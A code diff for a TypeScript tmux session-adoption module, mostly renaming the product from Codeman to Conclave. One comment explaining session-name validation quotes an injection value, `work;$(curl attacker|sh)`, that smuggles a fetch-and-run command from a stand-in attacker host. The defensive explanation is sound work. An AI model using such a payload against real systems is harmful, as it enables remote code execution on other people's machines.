@@ -1,6 +1,6 @@
 /**
  * @fileoverview Pure core for FOREIGN tmux sessions, the ones a human started
- * by hand, which Codeman neither created nor owns.
+ * by hand, which Conclave neither created nor owns.
  *
  * Everything here is a string in / structure out, so all three locations (local,
  * inside a container, across ssh) go through ONE probe script, ONE parser and ONE
@@ -65,7 +65,7 @@
  *   grouped + `window-size largest`  -> target stays  200x49
  *
  * A window is one object with one size; a group shares the object. So attaching
- * from Codeman resizes a session someone else is actively viewing, exactly like
+ * from Conclave resizes a session someone else is actively viewing, exactly like
  * any second tmux client does: that is tmux's normal behavior, and it reverses
  * when we detach.
  *
@@ -318,7 +318,7 @@ export function parseForeignProbeOutput(stdout: string): ForeignProbeOutput {
  * would otherwise be tried before `opencode`'s; length order is what keeps a
  * short generic name from claiming a pane that belongs to a longer one.
  *
- * ⚠️ Names are regex-ESCAPED. They reach here from `~/.codeman/clis.json`, and
+ * ⚠️ Names are regex-ESCAPED. They reach here from `~/.conclave/clis.json`, and
  * while the schema's SHELL_TOKEN already refuses the dangerous shapes, building
  * a pattern out of an unescaped foreign string is how a config value turns into
  * a regex. Escaping means the worst a bad name can do is match nothing.
@@ -339,7 +339,7 @@ export function foreignCliSignatures(): ReadonlyArray<{ mode: SessionMode; test:
     // on purpose: `SessionMode` is the CLOSED union of the stock ids, so a custom
     // entry has no SessionMode to be. Letting one through would put a value the
     // union does not contain on `SessionState.mode`. A custom CLI's pane falls to
-    // the `shell` answer below, which is the honest one: Codeman has no name for
+    // the `shell` answer below, which is the honest one: Conclave has no name for
     // it, and an adopted wrapper runs `attach` either way.
     if (!entry.stock) continue;
     for (const binary of entry.discovery.binaries) {
@@ -503,39 +503,39 @@ function truncate(s: string): string {
 }
 
 // ===========================================================================
-// Exclusion: never adopt what Codeman already owns
+// Exclusion: never adopt what Conclave already owns
 // ===========================================================================
 
-/** tmux servers Codeman runs itself. Sessions on these are never "foreign". */
-const CODEMAN_SOCKET_BASENAMES = new Set(['codeman', 'codeman-remote', 'codeman-docker']);
+/** tmux servers Conclave runs itself. Sessions on these are never "foreign". */
+const CONCLAVE_SOCKET_BASENAMES = new Set(['conclave', 'conclave-remote', 'conclave-docker']);
 
-/** Session names Codeman mints. */
-const CODEMAN_SESSION_PREFIXES = ['codeman-', 'claudeman-'];
+/** Session names Conclave mints. */
+const CONCLAVE_SESSION_PREFIXES = ['conclave-', 'claudeman-'];
 
 /**
- * Is this pane one of Codeman's own, at any location?
+ * Is this pane one of Conclave's own, at any location?
  *
- * Excluding them is not cosmetic. Locally it stops Codeman from adopting its own
+ * Excluding them is not cosmetic. Locally it stops Conclave from adopting its own
  * sessions (which would attach a second PTY to a live pane). On a remote host or
  * inside a container it stops the SAME session from being reachable through two
- * different code paths: `remote-hosts.listRemoteCodemanSessions` already owns
- * the `tmux -L codeman` case there, and two paths to one session is how the two
+ * different code paths: `remote-hosts.listRemoteConclaveSessions` already owns
+ * the `tmux -L conclave` case there, and two paths to one session is how the two
  * end up disagreeing about ownership.
  *
  * @param ownSocket this instance's own socket name (`resolveTmuxSocketName()`),
  *                  which is instance-scoped and therefore not a constant.
  */
-export function isCodemanOwnedPane(
+export function isConclaveOwnedPane(
   pane: Pick<ForeignPaneProbe, 'socketPath' | 'sessionName'>,
   ownSocket: string
 ): boolean {
   const socketName = basenameOf(pane.socketPath);
   if (socketName === ownSocket) return true;
-  if (CODEMAN_SOCKET_BASENAMES.has(socketName)) return true;
-  // A `codeman-<instance>` socket belongs to another Codeman instance even when
+  if (CONCLAVE_SOCKET_BASENAMES.has(socketName)) return true;
+  // A `conclave-<instance>` socket belongs to another Conclave instance even when
   // THIS instance runs on a different one.
-  if (socketName.startsWith('codeman-')) return true;
-  return CODEMAN_SESSION_PREFIXES.some((p) => pane.sessionName.startsWith(p));
+  if (socketName.startsWith('conclave-')) return true;
+  return CONCLAVE_SESSION_PREFIXES.some((p) => pane.sessionName.startsWith(p));
 }
 
 // ===========================================================================
@@ -563,7 +563,7 @@ export function isCodemanOwnedPane(
  *   execSync(`bash -c ${JSON.stringify(launchCmd)}`)  ->  BOTH files created
  *
  * So a session called `work;$(curl attacker|sh)` sitting on the default socket
- * would run as the Codeman server account the moment someone clicked Open. The
+ * would run as the Conclave server account the moment someone clicked Open. The
  * name never reaches a command at all now: a candidate that fails this test is
  * dropped during discovery, so it has no id, and the adopt endpoint re-resolves
  * through that same discovery and can only 404.
@@ -620,7 +620,7 @@ export function foreignSessionId(
 }
 
 /**
- * What names one foreign tmux session across every location Codeman can reach.
+ * What names one foreign tmux session across every location Conclave can reach.
  * A socket path and a session name are not enough on their own: a socket path is
  * only meaningful INSIDE its location. Containers commonly run tmux as root
  * (`/tmp/tmux-0/default`) with default names `0`, `1`, so session `0` in two
@@ -678,12 +678,12 @@ function fnv1a(input: string): string {
 
 /**
  * Our grouped view session's name on the FOREIGN server. Deliberately prefixed
- * `codeman-view-` so a human looking at their own `tmux ls` can see what joined
- * them, and so a second Codeman's discovery excludes it (the `codeman-` prefix
+ * `conclave-view-` so a human looking at their own `tmux ls` can see what joined
+ * them, and so a second Conclave's discovery excludes it (the `conclave-` prefix
  * rule above).
  */
 export function foreignViewSessionName(sessionId: string): string {
-  return `codeman-view-${sessionId.slice(0, 8)}`;
+  return `conclave-view-${sessionId.slice(0, 8)}`;
 }
 
 // ===========================================================================
@@ -722,7 +722,7 @@ export interface ForeignAttachTarget {
  *   joined `work-prod`, with nothing matching it created a fresh shell, and on a
  *   socket with no server it STARTED one. This line re-runs every time the wrapper
  *   pane is respawned, and boot recovery does that for every dead pane, so once the
- *   owner exits their session the next Codeman restart would leave a new shell on
+ *   owner exits their session the next Conclave restart would leave a new shell on
  *   their machine, in their container or on their ssh host. `=` is what makes the
  *   check exact (no prefix match), and `2>/dev/null` keeps tmux's own "no server"
  *   noise out of the pane: the message we print says it better. The check only holds
@@ -743,17 +743,17 @@ export interface ForeignAttachTarget {
  *   used to hang off `||` "for a tmux too old to group", but `||` fires on ANY
  *   `new-session` failure. The one that actually happens is a leftover view with
  *   the same name (the in-container leak described above): measured, `new-session`
- *   answers `duplicate session: codeman-view-…` and the fallback then handed the
+ *   answers `duplicate session: conclave-view-…` and the fallback then handed the
  *   user a read-only client showing the owner's status bar, where everything typed
  *   is dropped while the API reports success. That is the worst shape a failure can
  *   take here. So: clear OUR OWN stale view first, then either group successfully
  *   or exit with a message.
  * - The `kill-session` is safe by construction and cannot touch the human's work:
- *   the name is `codeman-view-<our own session id>`, `=` makes the match exact, and
+ *   the name is `conclave-view-<our own session id>`, `=` makes the match exact, and
  *   killing a session in a group removes only that session (measured: the owner's
  *   `work` survived its grouped view being killed). `2>/dev/null` because "no such
  *   session" is the normal case, not an error.
- * - ⚠️ Nothing here touches the prefix table, unlike the nested servers Codeman runs
+ * - ⚠️ Nothing here touches the prefix table, unlike the nested servers Conclave runs
  *   itself (`nestedPrefixTableResetCommands`). Our own socket already has its table
  *   reduced by `createSession`, but key tables are SERVER-WIDE, so reducing the foreign
  *   one would rewrite the owner's keys for every session on their server, and it would
@@ -761,7 +761,7 @@ export interface ForeignAttachTarget {
  *   bindings stay reachable from a tab, behind our own `send-prefix`, as theirs to use.
  * - ⚠️ While the view exists the window has two sessions holding it, so an owner's
  *   `kill-session` on their own session leaves the window alive under the view
- *   (measured on tmux 3.4: `tmux ls` then shows only `codeman-view-…`, the shell keeps
+ *   (measured on tmux 3.4: `tmux ls` then shows only `conclave-view-…`, the shell keeps
  *   running) until the tab closes and `destroy-unattached` lets go of it. Exiting the
  *   shell inside the pane ends it at once, view and all. Nothing here can tell the two
  *   apart without a hook on the owner's server, which is not ours to install.
@@ -776,12 +776,14 @@ export function buildForeignTmuxInvocation(target: ForeignAttachTarget): string 
   const exact = fshq(`=${target.targetSession}`);
   const v = fshq(target.viewSession);
   const gone = fshq(
-    `Codeman: session ${target.targetSession} is gone. Codeman never creates a session it does not own.`
+    `Conclave: session ${target.targetSession} is gone. Conclave never creates a session it does not own.`
   );
-  const noTmux = fshq('Codeman: tmux was not found here, so the session could not be opened. It may still be running.');
+  const noTmux = fshq(
+    'Conclave: tmux was not found here, so the session could not be opened. It may still be running.'
+  );
   const tmuxCheck = `command -v tmux >/dev/null 2>&1 || { echo ${noTmux}; exit 127; }`;
   const guard = `tmux -S ${sock} has-session -t ${exact} 2>/dev/null || { echo ${gone}; exit 1; }`;
-  // Our own leftover view from a previous adoption of the same Codeman session.
+  // Our own leftover view from a previous adoption of the same Conclave session.
   const dropStaleView = `tmux -S ${sock} kill-session -t ${fshq(`=${target.viewSession}`)} 2>/dev/null || true`;
   const group =
     `exec tmux -u -S ${sock} new-session -t ${t} -s ${v} \\; ` +
@@ -811,10 +813,10 @@ export interface ForeignDockerAttachOptions extends ForeignAttachTarget {
 export function buildForeignDockerAttachCommand(opts: ForeignDockerAttachOptions): string {
   const name = fshq(opts.containerName);
   const notFound = fshq(
-    `Codeman: container ${opts.containerName} not found. Codeman never creates a container it does not own.`
+    `Conclave: container ${opts.containerName} not found. Conclave never creates a container it does not own.`
   );
   const notRunning = fshq(
-    `Codeman: container ${opts.containerName} is not running. Codeman never starts a container it does not own.`
+    `Conclave: container ${opts.containerName} is not running. Conclave never starts a container it does not own.`
   );
   const inspect = `${opts.dockerBase} inspect ${name} >/dev/null 2>&1 || { echo ${notFound}; exit 1; }`;
   const running =
@@ -841,7 +843,7 @@ export function buildForeignDockerAttachCommand(opts: ForeignDockerAttachOptions
  * exec process.
  *
  * Killing a session by name affects ONLY that session, never the group's other
- * members, so this can only ever remove the view Codeman created, never the
+ * members, so this can only ever remove the view Conclave created, never the
  * human's session it is grouped with. Sibling of `buildDockerKillCommand`, and
  * fired best-effort on the same path.
  */
